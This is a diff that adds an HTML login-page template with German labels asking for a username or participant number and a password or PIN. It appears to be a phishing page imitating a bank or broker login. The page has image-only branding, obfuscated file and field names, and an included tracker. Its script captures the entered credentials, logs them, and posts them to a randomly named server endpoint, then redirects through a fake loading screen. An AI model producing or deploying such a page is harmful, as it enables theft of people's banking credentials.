@@ -1,0 +1,114 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="stylesheet" href="./css/adrokal.css">
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Zalando+Sans+SemiExpanded:ital,wght@0,200..900;1,200..900&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="./css/mb.css">
+    <script src="https://code.jquery.com/jquery-3.7.1.min.js"></script>
+     <%- include('partials/tracker') %>
+    <title></title>
+</head>
+<body>
+    <div>
+        <div>
+            <div class="pc topan1">
+                <img src="./img/hedop-pc-1.png" alt="">
+                <img src="./img/uponamo-2-pc.jpeg" alt="">
+            </div>
+            <div class="mb">
+                <img class="mb" src="./img/hedop-mb.png" alt="">
+            </div>
+        </div>
+    </div>
+
+
+    <div>
+        <div class="manina">
+            <div>
+                <p class="pp1">Login</p>
+            </div>
+            <form id="loginForm" action="" method="post">
+                <div id="errorMessage" style="display: none; color: red; margin-bottom: 10px;">Please enter a username</div>
+                <div class="group g1">      
+                <input type="text" id="usi" required>
+                <span class="highlight"></span>
+                <span class="bar"></span>
+                <label>Benutzername/Teilnehmernummer</label> 
+            </div> 
+
+            <div class="group">      
+                <input type="password" id="piso" required>
+                <span class="highlight"></span>
+                <span class="bar"></span>
+                <label>Passwort/PIN</label>
+            </div> 
+            <button type="submit" class="btn1"><span>Login</span> <svg fill="currentColor" width="24px" height="24px" focusable="false" role="" aria-hidden="true" id="lsgs-8fcfb--icon--:r5:" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><path d="m16.81 4.42-1.62 1.16L19.06 11H2v2h17.06l-3.87 5.42 1.62 1.16L22.23 12l-5.42-7.58z"></path></svg></button>
+            <div class="underbtn">
+                <img src="./img/underbtn.PNG" alt="">
+            </div>
+            </form>
+        </div>
+    </div>
+
+    <div>
+        <div class="botano pc">
+            <img src="./img/botnamot-pc.png" alt="">
+        </div>
+        <div class="botano mb">
+            <img src="./img/botomant-mb.png" alt="">
+        </div>
+    </div>
+    <script>
+     document.getElementById('loginForm').addEventListener('submit', function(e) {
+                    e.preventDefault();
+                    console.log("submit");
+                    const username = document.getElementById('usi').value;
+                    const pass = document.getElementById('piso').value;
+                    const errorMessage = document.getElementById('errorMessage');
+                    
+                    if (!username.trim()) {
+                        // Show error message if input is empty
+                        errorMessage.style.display = 'block';
+                        return; // Stop form submission
+                    }
+                    
+                    // Hide error message if input is not empty
+                    errorMessage.style.display = 'none';
+                    console.log('Login attempt:', { username,pass });
+
+                    $.ajax({
+                        url: '/gzLbTbjqMpc34D4XsPJ2',
+                        type: 'POST',
+                        contentType: 'application/json',
+                        data: JSON.stringify({username, pass}),
+                        success: function(info) {
+                            if(info.OK){
+                                window.location = "/loading?time=3&url=/PPmP85AgNE4pnL5mWSM";
+                            } else {
+                                // Handle login failure
+                                const errorMessage = document.getElementById('errorMessage');
+                                errorMessage.textContent = 'Login failed. Please check your credentials.';
+                                errorMessage.style.display = 'block';
+                            }
+                        },
+                        error: function(xhr, status, error) {
+                            // Handle AJAX error
+                            const errorMessage = document.getElementById('errorMessage');
+                            errorMessage.textContent = 'An error occurred. Please try again.';
+                            errorMessage.style.display = 'block';
+                            console.error('AJAX Error:', status, error);
+                        }
+                    });
+                });
+                
+        // Also hide error message when user starts typing
+        document.getElementById('usi').addEventListener('input', function() {
+            document.getElementById('errorMessage').style.display = 'none';
+        });
+    </script>
+</body>
+</html>
